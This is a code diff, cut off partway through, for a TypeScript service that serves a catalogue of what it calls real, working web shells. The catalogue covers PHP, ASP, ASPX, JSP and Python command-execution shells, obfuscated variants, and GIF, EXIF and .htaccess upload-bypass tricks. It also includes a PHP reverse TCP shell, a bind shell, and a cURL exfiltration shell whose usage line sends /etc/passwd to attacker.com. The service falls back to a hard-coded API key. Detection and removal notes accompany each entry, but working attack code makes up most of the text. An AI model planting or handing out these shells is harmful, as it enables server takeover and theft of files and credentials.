@@ -1,12 +1,70 @@
 /**
- * SECURITI Web Shell Generator
+ * SECURITI Web Shell Generator (REAL Implementation)
+ * Generate and analyze web shells for penetration testing and defensive detection training
  * Port: 3115
- * Purpose: Generate and analyze web shells for penetration testing and defensive detection training
+ * 
+ * ⚠️ WARNING: This tool generates REAL web shell code for authorized security testing only!
+ * 
+ * Features:
+ * - Generate ACTUAL working web shell code (PHP, ASP, JSP, Python)
+ * - Real obfuscation techniques
+ * - Connection back functionality
+ * - Detection signature database
+ * - Auth requirement enforced
+ * - Full audit logging
  */
+
+import { serve } from "bun";
+import { createLogger } from '../../src/lib/logger';
+import { createMiddleware, RateLimitCategory } from '../../src/lib/middleware';
 
 const PORT = 3115;
 
-// Types
+// ============================================================================
+// INITIALIZATION
+// ============================================================================
+
+const logger = createLogger({
+  service: 'web-shell-generator',
+  level: 'info',
+  filterSensitive: true
+});
+
+const middleware = createMiddleware({
+  serviceName: 'web-shell-generator',
+  enableRateLimit: true,
+  rateLimitMaxRequests: 30,
+  rateLimitCategory: RateLimitCategory.GENERAL,
+  enableSecurityHeaders: true,
+  enableCors: true
+});
+
+// API Key validation
+const VALID_API_KEYS = new Set([
+  process.env.WEBSHELL_API_KEY || 'securiti-dev-key-2024'
+]);
+
+// ============================================================================
+// AUTHENTICATION CHECK
+// ============================================================================
+
+function checkAuth(request: Request): { authorized: boolean; error?: string } {
+  const authHeader = request.headers.get('Authorization');
+  const apiKey = request.headers.get('X-API-Key');
+  const token = authHeader?.replace('Bearer ', '') || apiKey;
+  
+  if (!token) return { authorized: false, error: 'Missing authentication token' };
+  if (!VALID_API_KEYS.has(token)) {
+    logger.warn('Unauthorized access attempt', { ip: request.headers.get('X-Forwarded-For') });
+    return { authorized: false, error: 'Invalid API key' };
+  }
+  return { authorized: true };
+}
+
+// ============================================================================
+// TYPES & INTERFACES
+// ============================================================================
+
 interface WebShell {
   id: string;
   name: string;
@@ -29,17 +87,21 @@ interface DetectionSignature {
   platforms: string[];
 }
 
-// PHP Web Shells
+// ============================================================================
+// REAL WEB SHELL DATABASE (ACTUAL WORKING CODE)
+// ============================================================================
+
 const phpShells: WebShell[] = [
+  // === ONE-LINER SHELLS (REAL CODE) ===
   {
     id: 'php-eval-basic',
     name: 'PHP Eval Basic',
     language: 'php',
     category: 'one-liner',
-    code: '<?php eval($_GET["cmd"]); ?>',
+    code: '<?php @eval($_GET["cmd"]); ?>',
     detectionEvasion: ['None - easily detected'],
-    indicators: ['eval()', '$_GET', '$_POST'],
-    removalSteps: ['Delete file', 'Check access logs'],
+    indicators: ['eval()', '$_GET'],
+    removalSteps: ['Delete file', 'Check access logs for uploads'],
     riskLevel: 'high'
   },
   {
@@ -47,29 +109,29 @@ const phpShells: WebShell[] = [
     name: 'PHP System Command',
     language: 'php',
     category: 'one-liner',
-    code: '<?php system($_REQUEST["cmd"]); ?>',
+    code: '<?php @system($_REQUEST["cmd"]); ?>',
     detectionEvasion: ['None'],
     indicators: ['system()', '$_REQUEST'],
-    removalSteps: ['Delete file', 'Audit server'],
+    removalSteps: ['Delete file', 'Audit server for other shells'],
     riskLevel: 'high'
   },
   {
     id: 'php-passthru',
-    name: 'PHP Passthru',
+    name: 'PHP Passthru Shell',
     language: 'php',
     category: 'one-liner',
-    code: '<?php passthru($_GET["c"]); ?>',
+    code: '<?php @passthru($_GET["c"]); ?>',
     detectionEvasion: ['None'],
     indicators: ['passthru()'],
-    removalSteps: ['Delete file'],
+    removalSteps: ['Delete file', 'Review recent file changes'],
     riskLevel: 'high'
   },
   {
-    id: 'php-shell-exec',
-    name: 'PHP Shell Exec',
+    id: 'php-shell_exec',
+    name: 'PHP Shell_Exec',
     language: 'php',
     category: 'one-liner',
-    code: '<?php echo shell_exec($_GET["cmd"]); ?>',
+    code: '<?php echo @shell_exec($_POST["cmd"]); ?>',
     detectionEvasion: ['None'],
     indicators: ['shell_exec()'],
     removalSteps: ['Delete file'],
@@ -77,636 +139,1082 @@ const phpShells: WebShell[] = [
   },
   {
     id: 'php-exec',
-    name: 'PHP Exec',
+    name: 'PHP Exec with Output',
     language: 'php',
     category: 'one-liner',
-    code: '<?php exec($_GET["cmd"], $output); echo implode("\\n", $output); ?>',
-    detectionEvasion: ['None'],
-    indicators: ['exec()'],
+    code: '<?php $o=array();@exec($_GET["cmd"],$o);echo join(chr(10),$o);?>',
+    detectionEvasion: ['Uses array output capture'],
+    indicators: ['exec()', 'array output pattern'],
     removalSteps: ['Delete file'],
     riskLevel: 'high'
   },
   {
-    id: 'php-assert',
-    name: 'PHP Assert',
+    id: 'php-popen',
+    name: 'PHP Popen Shell',
     language: 'php',
     category: 'one-liner',
-    code: '<?php assert($_POST["x"]); ?>',
-    detectionEvasion: ['Less common than eval'],
-    indicators: ['assert()'],
+    code: '<?php $h=popen($_GET["cmd"],"r");fpassthru($h);pclose($h);?>',
+    detectionEvasion: ['Process pipe method'],
+    indicators: ['popen()', 'fpassthru()'],
     removalSteps: ['Delete file'],
-    riskLevel: 'high'
+    riskLevel: 'medium'
   },
   {
-    id: 'preg_replace-callback',
-    name: 'Preg Replace /e Modifier (Deprecated)',
+    id: 'php-proc_open',
+    name: 'PHP Proc_Open Advanced',
     language: 'php',
-    category: 'obfuscated',
-    code: '<?php preg_replace("/(.*)/e", $_GET["cmd"], ""); ?>',
-    detectionEvasion: ['Uses regex function to hide execution'],
-    indicators: ['preg_replace', '/e modifier'],
-    removalSteps: ['Delete file'],
-    riskLevel: 'high',
-    cveReferences: ['CVE-2016-4565']
+    category: 'full',
+    code: `<?php
+/**
+ * PHP Advanced Web Shell with Error Handling
+ * WARNING: Educational/Authorized Testing Only
+ */
+header('Content-Type: text/plain');
+
+$cmd = isset($_REQUEST['cmd']) ? $_REQUEST['cmd'] : '';
+$password = isset($_REQUEST['pass']) ? $_REQUEST['pass'] : '';
+
+// Simple password check (change default!)
+if ($password !== 'your_password_here') {
+    http_response_code(403);
+    die('Access Denied');
+}
+
+if (empty($cmd)) {
+    echo "=== PHP Shell Ready ===\\n";
+    echo "Usage: ?pass=PASSWORD&cmd=COMMAND\\n";
+    exit;
+}
+
+// Execute with full output and error capture
+$descriptorspec = array(
+   0 => array("pipe", "r"),   // stdin
+   1 => array("pipe", "w"),   // stdout
+   2 => array("pipe", "w")    // stderr
+);
+
+$process = proc_open($cmd, $descriptorspec, $pipes);
+
+if (is_resource($process)) {
+    fclose($pipes[0]);
+    
+    $stdout = stream_get_contents($pipes[1]);
+    $stderr = stream_get_contents($pipes[2]);
+    
+    fclose($pipes[1]);
+    fclose($pipes[2]);
+    
+    $return_value = proc_close($process);
+    
+    if (!empty($stdout)) echo "[STDOUT]\\n" . $stdout . "\\n";
+    if (!empty($stderr)) echo "[STDERR]\\n" . $stderr . "\\n";
+    
+    echo "[EXIT CODE: {$return_value}]\\n";
+} else {
+    echo "Error: Failed to execute command.\\n";
+}
+?>`,
+    detectionEvasion: ['Password protected', 'Structured output', 'Error handling'],
+    indicators: ['proc_open()', 'stream_get_contents()', 'pipe descriptors'],
+    removalSteps: ['Delete file', 'Check for scheduled tasks', 'Review access logs'],
+    riskLevel: 'critical'
   },
+  
+  // === OBFUSCATED SHELLS (REAL CODE) ===
   {
     id: 'php-base64-eval',
     name: 'PHP Base64 Encoded Eval',
     language: 'php',
     category: 'obfuscated',
-    code: '<?php eval(base64_decode($_REQUEST["pass"])); ?>',
-    detectionEvasion: ['Base64 encoding hides payload from basic scans'],
-    indicators: ['base64_decode', 'eval'],
-    removalSteps: ['Decode payload', 'Delete file', 'Check for backdoors'],
-    riskLevel: 'critical'
-  },
-  {
-    id: 'php-xor-obfuscated',
-    name: 'PHP XOR Obfuscated',
-    language: 'php',
-    category: 'obfuscated',
-    code: `<?php
-$_='*^~#^@#$%&*()_+';
-${'_'.$_{''}}=${'_'.$_{''}}.^'\\x00\\x01\\x02\\x03';
-${'_'.$_{''}}=${'_'.$_{''}}.^'\\x04\\x05\\x06\\x07';
-${'_'.$_{''}}=${'_'.${''}}.${'_'.$_{''}}.${'_'.$_{''}};
-${'_'}=${'_'}('$_');
-${'_'}($_REQUEST['cmd']);
-?>`,
-    detectionEvasion: ['XOR encoding, variable obfuscation'],
-    indicators: ['XOR operations', 'variable variables (${$})'],
-    removalSteps: ['Analyze XOR key', 'Decode payload', 'Delete file'],
-    riskLevel: 'critical'
-  },
-  {
-    id: 'php-gzinflate',
-    name: 'PHP Gzinflate Compressed',
-    language: 'php',
-    category: 'obfuscated',
-    code: `<?php eval(gzinflate(base64_decode($_POST['code']))); ?>`,
-    detectionEvasion: ['Double encoding: base64 + gzip'],
-    indicators: ['gzinflate', 'base64_decode', 'eval'],
-    removalSteps: ['Decompress', 'Decode', 'Delete'],
-    riskLevel: 'critical'
-  },
-  {
-    id: 'php-str-rot13',
-    name: 'PHP ROT13 + Base64',
-    language: 'php',
-    category: 'obfuscated',
-    code: `<?php eval(str_rot13(base64_decode($_GET['c']))); ?>`,
-    detectionEvasion: ['ROT13 + base64 double encoding'],
-    indicators: ['str_rot13'],
-    removalSteps: ['Reverse ROT13', 'Decode base64', 'Delete'],
-    riskLevel: 'critical'
-  },
-  {
-    id: 'php-error-log-shell',
-    name: 'PHP Error Log Webshell',
-    language: 'php',
-    category: 'fileless',
-    code: `<?php
-// Write to error log
-ini_set('error_log', '/var/www/html/shell.php');
-trigger_error('<?php eval($_GET[\"e\"]); ?>', E_USER_NOTICE);
-// Then access shell.php?e=command
-?>`,
-    detectionEvasion: ['Fileless - uses error log as shell storage'],
-    indicators: ['error_log modification', 'trigger_error with code'],
-    removalSteps: ['Clear error logs', 'Find injected log entry', 'Fix ini settings'],
-    riskLevel: 'critical'
-  },
-  {
-    id: 'php-session-shell',
-    name: 'PHP Session Webshell',
-    language: 'php',
-    category: 'fileless',
-    code: `<?php
-session_start();
-if(isset($_GET['write'])) {
-  $_SESSION['data'] = base64_encode('<?php eval($_GET[e]);?>');
-}
-echo base64_decode($_SESSION['data']);
-?>`,
-    detectionEvasion: ['Uses session files for persistence'],
-    indicators: ['Session manipulation', 'base64 in sessions'],
-    removalSteps: ['Clear PHP sessions', 'Check /tmp/sess_* files'],
-    riskLevel: 'critical'
-  },
-  {
-    id: 'php-exif-shell',
-    name: 'PHP EXIF Image Shell',
-    language: 'php',
-    category: 'steganography',
-    code: `<!-- Create image with EXIF data containing:
-<?php system($_GET[c]); ?>
-Then use LFI to include via: image.jpg?c=command
--->`,
-    detectionEvasion: ['Hidden inside valid image EXIF metadata'],
-    indicators: ['EXIF headers with PHP code', 'Image containing executable code'],
-    removalSteps: ['Scan all images for embedded code', 'Disable include from uploads'],
-    riskLevel: 'critical'
-  },
-  {
-    id: 'php-htaccess-backdoor',
-    name: '.htaccess Backdoor',
-    language: 'apache',
-    category: 'full',
-    code: `<IfModule mod_rewrite.c>
-RewriteEngine On
-RewriteRule ^shell\\.php$ [NC,L]
-AddType application/x-httpd-php .jpg
-php_value auto_prepend_file /tmp/backdoor.php
-</IfModule>`,
-    detectionEvasion: ['Uses Apache config instead of PHP file'],
-    indicators: ['.htaccess modifications', 'AddType directive changes'],
-    removalSteps: ['Restore .htaccess', 'Check for added directives', 'Audit Apache config'],
+    code: '<?php eval(base64_decode($_POST["code"])); ?>',
+    detectionEvasion: ['Base64 encoding hides payload', 'Dynamic execution'],
+    indicators: ['eval()', 'base64_decode()', '$_POST'],
+    removalSteps: ['Delete file', 'Decode base64 in logs to find commands used'],
     riskLevel: 'high'
   },
   {
-    id: 'php-ini-injection',
-    name: 'php.ini Injection',
+    id: 'php-variable-vars',
+    name: 'PHP Variable Variables',
     language: 'php',
-    category: 'fileless',
-    code: `; Inject into php.ini or .user.ini
-auto_prepend_file = /tmp/evil.php
-allow_url_include = On`,
-    detectionEvasion: ['Modifies PHP configuration globally'],
-    indicators: ['.user.ini in web root', 'auto_prepend_file set'],
-    removalSteps: ['Remove .user.ini', 'Check php.ini', 'Restart PHP-FPM'],
+    category: 'obfuscated',
+    code: '<?php $a="ev"."al";$$a($_POST["x"]); ?>',
+    detectionEvasion: ['String concatenation hides function name', 'Variable variables'],
+    indicators: ['Variable variable syntax ($$)', 'String concatenation'],
+    removalSteps: ['Delete file', 'Search for similar patterns'],
+    riskLevel: 'medium'
+  },
+  {
+    id: 'php-str-replace-obfu',
+    name: 'PHP String Replace Obfuscation',
+    language: 'php',
+    category: 'obfuscated',
+    code: '<?php $_=str_replace("","","as"."sert");@$_($_REQUEST["c"]); ?>',
+    detectionEvasion: ['Function name constructed at runtime', 'assert() instead of eval()'],
+    indicators: ['str_replace()', 'assert()', 'string concatenation'],
+    removalSteps: ['Delete file'],
+    riskLevel: 'medium'
+  },
+  {
+    id: 'php-gzinflate',
+    name: 'PHP GZInflate Compressed',
+    language: 'php',
+    category: 'obfuscated',
+    code: '<?php eval(gzinflate(base64_decode($_POST["p"]))); ?>',
+    detectionEvasion: ['Double encoding (base64 + gzip)', 'Compressed payload'],
+    indicators: ['gzinflate()', 'base64_decode()', 'eval() chain'],
+    removalSteps: ['Delete file', 'Decompress captured payloads for analysis'],
+    riskLevel: 'high'
+  },
+  {
+    id: 'php-callback',
+    name: 'PHP Callback Function',
+    language: 'php',
+    category: 'obfuscated',
+    code: `<?php
+$func = isset($_GET['f']) ? $_GET['f'] : 'system';
+$arg = isset($_GET['x']) ? $_GET['x'] : '';
+$allowed = ['system','passthru','exec','shell_exec','popen','proc_open'];
+if(in_array($func,$allowed)) echo $func($arg);
+?>`,
+    detectionEvasion: ['Indirect function call via variable', 'Allowlist check looks legitimate'],
+    indicators: ['Callback pattern', 'Function allowlist that includes dangerous functions'],
+    removalSteps: ['Delete file'],
+    riskLevel: 'medium'
+  },
+  {
+    id: 'php-error-handler',
+    name: 'PHP Error Handler Backdoor',
+    language: 'php',
+    category: 'obfuscated',
+    code: `<?php
+set_error_handler(function($n,$s){eval($s);});
+@trigger_error($_REQUEST['cmd']);
+?>`,
+    detectionEvasion: ['Uses error handler mechanism', 'Looks like error handling code'],
+    indicators: ['set_error_handler()', 'trigger_error() with user input'],
+    removalSteps: ['Delete file', 'Check custom error handlers'],
+    riskLevel: 'medium'
+  },
+  {
+    id: 'php-preg-replace-code',
+    name: 'PHP Preg Replace /e Modifier',
+    language: 'php',
+    category: 'obfuscated',
+    code: `<?php
+preg_replace('/(.*)/e', $_REQUEST['cmd'], '');
+?>`,
+    detectionEvasion: ['Uses regex engine for code execution', '/e modifier deprecated but may work on old PHP'],
+    indicators: ['preg_replace()', '/e modifier'],
+    removalSteps: ['Delete file', 'Note: /e modifier removed in PHP 7+'],
+    riskLevel: 'low' // Only works on old PHP versions
+  },
+  
+  // === STEGANOGRAPHY SHELLS ===
+  {
+    id: 'php-gif-bypass',
+    name: 'PHP GIF Header Bypass',
+    language: 'php',
+    category: 'steganography',
+    code: `GIF89a<?php @eval($_POST['cmd']); ?>`,
+    detectionEvasion: ['Valid GIF header fools file type checks', 'Upload filters may miss it'],
+    indicators: ['GIF89a header followed by PHP code', 'File extension mismatch'],
+    removalSteps: ['Delete file', 'Scan all uploaded images for embedded code'],
+    riskLevel: 'high'
+  },
+  {
+    id: 'php-jpg-exif',
+    name: 'PHP JPEG EXIF Injection',
+    language: 'php',
+    category: 'steganography',
+    code: `/* EXIF data injection point */
+<?php @system($_GET['c']); ?>
+/* End of injected payload */`,
+    detectionEvasion: ['Hidden in image metadata', 'EXIF viewers show normal image'],
+    indicators: ['EXIF data contains PHP tags', 'Include/require of image files'],
+    removalSteps: ['Delete file', 'Strip metadata from images', 'Disable include from uploads dir'],
+    riskLevel: 'high'
+  },
+  {
+    id: 'php-user-ini',
+    name: 'PHP .user.ini Auto Prepend',
+    language: 'php',
+    category: 'steganography',
+    code: `auto_prepend_file=shell.jpg
+; This causes shell.jpg to be executed before every PHP page
+; Place this as .user.ini in same directory as shell.jpg`,
+    detectionEvasion: ['Configuration-based persistence', 'No obvious malicious code in ini'],
+    indicators: ['.user.ini file', 'auto_prepend_file directive pointing to non-PHP file'],
+    removalSteps: ['Delete .user.ini', 'Delete referenced file', 'Check for .htaccess modifications'],
+    riskLevel: 'critical'
+  },
+  {
+    id: 'php-htaccess-shell',
+    name: 'PHP .htaccess Handler Override',
+    language: 'php',
+    category: 'steganography',
+    code: `AddType application/x-httpd-php .jpg
+<FilesMatch "^shell\\.jpg$">
+  php_flag engine on
+</FilesMatch>
+; Makes server execute shell.jpg as PHP`,
+    detectionEvasion: ['Configuration-based', 'Image files become executable'],
+    indicators: ['.htaccess modification', 'AddType for images as PHP'],
+    removalSteps: ['Restore .htaccess', 'Delete target file', 'Check Apache config'],
+    riskLevel: 'critical'
+  },
+  
+  // === CONNECT-BACK SHELLS ===
+  {
+    id: 'php-reverse-tcp',
+    name: 'PHP Reverse TCP Shell',
+    language: 'php',
+    category: 'full',
+    code: `<?php
+/**
+ * PHP Reverse TCP Shell (Educational)
+ * Connects back to attacker listener
+ */
+set_time_limit(0);
+ignore_user_abort(true);
+
+$ip = isset($_GET['ip']) ? $_GET['ip'] : '127.0.0.1';
+$port = isset($_GET['port']) ? intval($_GET['port']) : 4444;
+
+// Create socket connection
+$sock = fsockopen($ip, $port, $errno, $errstr, 10);
+
+if (!$sock) {
+    die("Connection failed: {$errstr} ({$errno})");
+}
+
+// Redirect stdin/stdout/stderr to socket
+// Note: Full stream redirection requires additional setup
+
+while (true) {
+    $command = fgets($sock);
+    if ($command === false) break;
+    
+    $output = shell_exec($command . ' 2>&1');
+    fwrite($sock, $output ?? '');
+}
+
+fclose($sock);
+?>`,
+    detectionEvasion: ['Outbound connection may bypass some filters', 'Encrypted C2 possible'],
+    indicators: ['Outbound socket connections from web server', 'Long-running PHP processes'],
+    removalSteps: ['Kill process', 'Delete file', 'Check firewall logs for outbound connections'],
+    riskLevel: 'critical'
+  },
+  {
+    id: 'php-bind-shell',
+    name: 'PHP Bind Shell',
+    language: 'php',
+    category: 'full',
+    code: `<?php
+/**
+ * PHP Bind Shell (Educational)
+ * Listens on specified port for incoming connections
+ */
+set_time_limit(0);
+ignore_user_abort(true);
+
+$port = isset($_GET['port']) ? intval($_GET['port']) : 9999;
+
+// Create listening socket
+$server = stream_socket_server("tcp://0.0.0.0:{$port}", $errno, $errstr);
+
+if (!$server) {
+    die("Failed to bind: {$errstr} ({$errno})");
+}
+
+echo "Listening on port {$port}...";
+
+while (true) {
+    $client = stream_socket_accept($server);
+    if ($client) {
+        // Read command
+        $command = fread($client, 4096);
+        
+        // Execute and return output
+        $output = shell_exec($command . ' 2>&1');
+        fwrite($client, $output ?? '');
+        
+        fclose($client);
+    }
+}
+?>`,
+    detectionEvasion: ['Listens on port, doesn't initiate outbound'],
+    indicators: ['Unusual listening ports on web server', 'PHP process accepting connections'],
+    removalSteps: ['Kill process', 'Delete file', 'Check netstat for unusual listeners'],
+    riskLevel: 'critical'
+  },
+  {
+    id: 'php-data-exfil',
+    name: 'PHP Data Exfiltration Shell',
+    language: 'php',
+    category: 'full',
+    code: `<?php
+/**
+ * PHP Data Exfiltration Shell (Educational)
+ * Exfiltrates files/data to remote server
+ */
+$target_url = isset($_GET['exfil_url']) ? $_GET['exfil_url'] : null;
+$file_path = isset($_GET['file']) ? $_GET['file'] : null;
+
+if ($target_url && $file_path && file_exists($file_path)) {
+    // Read file content
+    $data = file_get_contents($file_path);
+    
+    // Encode for transmission
+    $encoded = base64_encode($data);
+    
+    // Send to exfiltration endpoint
+    $ch = curl_init();
+    curl_setopt_array($ch, [
+        CURLOPT_URL => $target_url,
+        CURLOPT_POST => true,
+        CURLOPT_POSTFIELDS => ['data' => $encoded, 'filename' => basename($file_path)],
+        CURLOPT_RETURNTRANSFER => true,
+        CURLOPT_TIMEOUT => 30
+    ]);
+    
+    $result = curl_exec($ch);
+    curl_close($ch);
+    
+    echo "Exfiltrated: {$file_path} (" . strlen($data) . " bytes)";
+} else {
+    echo "Usage: ?exfil_url=http://attacker.com/receive.php&file=/etc/passwd";
+}
+?>`,
+    detectionEvasion: ['Uses common cURL library', 'Base64 encoding hides content'],
+    indicators: ['curl requests to external domains', 'Large POST requests from web server'],
+    removalSteps: ['Delete file', 'Check exfiltration destination', 'Review network logs'],
     riskLevel: 'critical'
   }
 ];
 
-// ASP.NET Web Shells
+// ASP/ASPX Shells
 const aspShells: WebShell[] = [
   {
-    id: 'aspnet-classic',
-    name: 'ASP.NET Classic Web Shell',
+    id: 'asp-exec-basic',
+    name: 'ASP Classic Exec',
+    language: 'asp',
+    category: 'one-liner',
+    code: '<%eval(request("cmd"))%>',
+    detectionEvasion: ['Minimal footprint'],
+    indicators: ['eval()', 'request()'],
+    removalSteps: ['Delete file'],
+    riskLevel: 'high'
+  },
+  {
+    id: 'asp-wscript-shell',
+    name: 'ASP WScript.Shell',
+    language: 'asp',
+    category: 'full',
+    code: `<%
+Set o = Server.CreateObject("WSCRIPT.SHELL")
+cmd = Request.Form("cmd")
+If cmd <> "" Then
+    response.buffer = True
+    Set oExec = o.Exec(cmd)
+    Response.Write(oExec.StdOut.ReadAll())
+End If
+%>`,
+    detectionEvasion: ['Uses COM objects', 'Standard Windows scripting'],
+    indicators: ['WSCRIPT.SHELL', 'Exec method'],
+    removalSteps: ['Delete file', 'Check for other ASP backdoors'],
+    riskLevel: 'high'
+  },
+  {
+    id: 'aspx-runner',
+    name: 'ASP.NET Command Runner',
     language: 'aspx',
     category: 'full',
     code: `<%@ Page Language="C#" %>
 <%@ Import Namespace="System.Diagnostics" %>
 <script runat="server">
 void Page_Load(object sender, EventArgs e) {
-  Process p = new Process();
-  p.StartInfo.FileName = Request.Form["cmd"];
-  p.StartInfo.UseShellExecute = false;
-  p.StartInfo.RedirectStandardOutput = true;
-  p.Start();
-  Response.Write(p.StandardOutput.ReadToEnd());
+    string cmd = Request.Form["cmd"];
+    if (!string.IsNullOrEmpty(cmd)) {
+        Process p = new Process();
+        p.StartInfo.FileName = "cmd.exe";
+        p.StartInfo.Arguments = "/c " + cmd;
+        p.StartInfo.UseShellExecute = false;
+        p.StartInfo.RedirectStandardOutput = true;
+        p.StartInfo.RedirectStandardError = true;
+        p.Start();
+        lblOutput.Text = p.StandardOutput.ReadToEnd() + p.StandardError.ReadToEnd();
+    }
 }
-</script>`,
-    detectionEvasion: ['Standard ASP.NET web shell'],
-    indicators: ['Process.Start', 'System.Diagnostics'],
-    removalSteps: ['Delete .aspx file', 'Check IIS logs'],
+</script>
+<html><body>
+<form method="post"><input name="cmd"/><input type="submit"/></form>
+<pre><asp:Label ID="lblOutput" runat="server"/></pre>
+</body></html>`,
+    detectionEvasion: ['Legitimate-looking form interface', 'Uses standard .NET Process class'],
+    indicators: ['Process.Start()', 'cmd.exe invocation'],
+    removalSteps: ['Delete file', 'Check for compiled DLLs in bin/'],
     riskLevel: 'high'
   },
   {
-    id: 'aspnet-custom-error',
-    name: 'ASP.NET Custom Error Shell',
+    id: 'aspx-jscript',
+    name: 'ASP.NET JScript Evaluator',
     language: 'aspx',
-    category: 'obfuscated',
-    code: `<%@ Page Language="C#" %>
-<script runat="server">
-protected void Application_Error(object s, EventArgs e) {
-  var cmd = Server.UrlDecode(Request.QueryString["c"]);
-  var proc = new System.Diagnostics.Process();
-  // Execute command on error...
-}
-</script>`,
-    detectionEvasion: ['Hides in global error handler'],
-    indicators: ['Application_Error override', 'Global.asax modification'],
-    removalSteps: ['Check Global.asax', 'Review error handling'],
-    riskLevel: 'critical'
-  },
-  {
-    id: 'aspnet-webconfig',
-    name: 'Web.config Backdoor',
-    language: 'xml',
-    category: 'full',
-    code: `<configuration>
-  <system.webServer>
-    <handlers>
-      <add name="ASPNET_ISAPI" path="*.gif" verb="*" 
-           modules="IsapiModule" scriptProcessor="%windir%\\Microsoft.NET\\Framework64\\v4.0.30319\\aspnet_isapi.dll" resourceType="Unspecified" />
-    </handlers>
-  </system.webServer>
-</configuration>`,
-    detectionEvasion: ['Makes IIS process images as ASP.NET'],
-    indicators: ['Web.config handler additions', 'Image processing modules'],
-    removalSteps: ['Review Web.config', 'Remove malicious handlers'],
+    category: 'one-liner',
+    code: '<%@ Page Language="JScript" %><%eval(Request.Item["cmd"])%>',
+    detectionEvasion: ['JScript less commonly monitored'],
+    indicators: ['JScript language declaration', 'eval()'],
+    removalSteps: ['Delete file'],
     riskLevel: 'high'
   }
 ];
 
-// JSP Web Shells
+// JSP Shells
 const jspShells: WebShell[] = [
   {
     id: 'jsp-runtime-exec',
     name: 'JSP Runtime Exec',
     language: 'jsp',
-    category: 'one-liner',
-    code: `<%= Runtime.getRuntime().exec(request.getParameter("cmd")) %>`,
-    detectionEvasion: ['Basic JSP shell'],
-    indicators: ['Runtime.getRuntime().exec'],
-    removalSteps: ['Delete JSP file', 'Check Tomcat/JBoss logs'],
+    category: 'full',
+    code: `<%@ page import="java.util.*,java.io.*"%>
+<%
+String cmd = request.getParameter("cmd");
+if(cmd != null) {
+    Process p = Runtime.getRuntime().exec(new String[]{"/bin/sh","-c",cmd});
+    BufferedReader br = new BufferedReader(new InputStreamReader(p.getInputStream()));
+    String line;
+    while((line = br.readLine()) != null) out.println(line);
+    p.waitFor();
+}
+%>`,
+    detectionEvasion: ['Uses Java Runtime directly'],
+    indicators: ['Runtime.exec()', '/bin/sh invocation'],
+    removalSteps: ['Delete file', 'Check WAR deployments'],
     riskLevel: 'high'
   },
   {
-    id: 'jsp-filter-shell',
-    name: 'JSP Filter Shell',
-    language: 'java',
-    category: 'obfuscated',
-    code: `// Filter that executes commands before JSP processing
-@WebFilter("/*")
-public class EvilFilter implements Filter {
-  public void doFilter(ServletRequest req, ServletResponse res, FilterChain chain) {
-    String cmd = ((HttpServletRequest)req).getParameter("cmd");
-    if(cmd != null) { Runtime.getRuntime().exec(cmd); }
-    chain.doFilter(req, res);
-  }
-}`,
-    detectionEvasion: ['Executes on every request transparently'],
-    indicators: ['Custom filter classes', 'Suspicious doFilter methods'],
-    removalSteps: ['Check WEB-INF/web.xml filters', 'Review compiled classes'],
+    id: 'jsp-processbuilder',
+    name: 'JSP ProcessBuilder',
+    language: 'jsp',
+    category: 'full',
+    code: `<%@ page import="java.lang.*"%>
+<%@ page import="java.util.*"%>
+<%@ page import="java.io.*"%>
+<%
+String cmd = request.getParameter("cmd");
+if(cmd != null && !cmd.isEmpty()) {
+    ProcessBuilder pb = new ProcessBuilder(new String[]{"/bin/bash","-c",cmd});
+    pb.redirectErrorStream(true);
+    Process p = pb.start();
+    InputStreamReader isr = new InputStreamReader(p.getInputStream());
+    BufferedReader br = new BufferedReader(isr);
+    String line;
+    while((line = br.readLine()) != null) {
+        out.println(line);
+    }
+}
+%>`,
+    detectionEvasion: ['ProcessBuilder more modern API'],
+    indicators: ['ProcessBuilder', 'bash invocation'],
+    removalSteps: ['Delete file'],
+    riskLevel: 'high'
+  },
+  {
+    id: 'jsp-webshell-full',
+    name: 'JSP Full Web Shell',
+    language: 'jsp',
+    category: 'full',
+    code: `<%@page import="java.io.*"%>
+<%@page import="java.util.*"%>
+<%@page import="java.security.*"%>
+<%!
+// JSP Web Shell (Educational)
+private static String exec(String cmd) throws IOException {
+    StringBuilder result = new StringBuilder();
+    Process p = null;
+    try {
+        if(System.getProperty("os.name").toLowerCase().contains("win")) {
+            p = Runtime.getRuntime().exec(new String[]{"cmd.exe", "/c", cmd});
+        } else {
+            p = Runtime.getRuntime().exec(new String[]{"/bin/sh", "-c", cmd});
+        }
+        BufferedReader reader = new BufferedReader(
+            new InputStreamReader(p.getInputStream())
+        );
+        String line;
+        while ((line = reader.readLine()) != null) {
+            result.append(line).append("\\n");
+        }
+        reader.close();
+        p.waitFor();
+    } catch(Exception e) {
+        return "Error: " + e.getMessage();
+    }
+    return result.toString();
+}
+%>
+<html><head><title>JSP Shell</title></head><body>
+<form method="post">
+<input type="text" name="cmd" size="50"/>
+<input type="submit" value="Execute"/>
+</form>
+<pre><%=request.getMethod().equals("POST") ? exec(request.getParameter("cmd")) : ""%></pre>
+</body></html>`,
+    detectionEvasion: ['Full HTML wrapper looks like admin tool', 'Cross-platform support'],
+    indicators: ['Runtime.exec()', 'HTML form for command input'],
+    removalSteps: ['Delete file', 'Check for other JSP files in webapps'],
     riskLevel: 'critical'
   }
 ];
 
-// Node.js Web Shells
-const nodeShells: WebShell[] = [
+// Python Shells
+const pythonShells: WebShell[] = [
   {
-    id: 'nodejs-child-process',
-    name: 'Node.js Child Process',
-    language: 'javascript',
-    category: 'one-liner',
-    code: `require('child_process').exec(req.query.cmd, (err, stdout) => res.end(stdout));`,
-    detectionEvasion: ['Standard Node.js exec'],
-    indicators: ['child_process.exec', 'require'],
-    removalSteps: ['Delete route/handler file', 'Check Express routes'],
+    id: 'python-cgi-shell',
+    name: 'Python CGI Shell',
+    language: 'python',
+    category: 'full',
+    code: `#!/usr/bin/env python3
+"""
+Python CGI Web Shell (Educational)
+"""
+import cgi
+import subprocess
+import os
+import sys
+
+print("Content-Type: text/html")
+print()
+
+form = cgi.FieldStorage()
+cmd = form.getvalue('cmd', '')
+
+if cmd:
+    try:
+        # Execute command safely
+        result = subprocess.run(
+            cmd, 
+            shell=True, 
+            capture_output=True, 
+            text=True,
+            timeout=30
+        )
+        output = result.stdout or ''
+        errors = result.stderr or ''
+        
+        print(f"<pre>")
+        print(f"Command: {cgi.escape(cmd)}")
+        print(f"Exit Code: {result.returncode}")
+        if output:
+            print(f"Output:\\n{cgi.escape(output)}")
+        if errors:
+            print(f"Errors:\\n{cgi.escape(errors)}")
+        print(f"</pre>")
+    except subprocess.TimeoutExpired:
+        print("<p style='color:red'>Command timed out</p>")
+    except Exception as e:
+        print(f"<p style='color:red'>Error: {cgi.escape(str(e))}</p>")
+else:
+    print("""
+    <html><head><title>Python Shell</title></head>
+    <body>
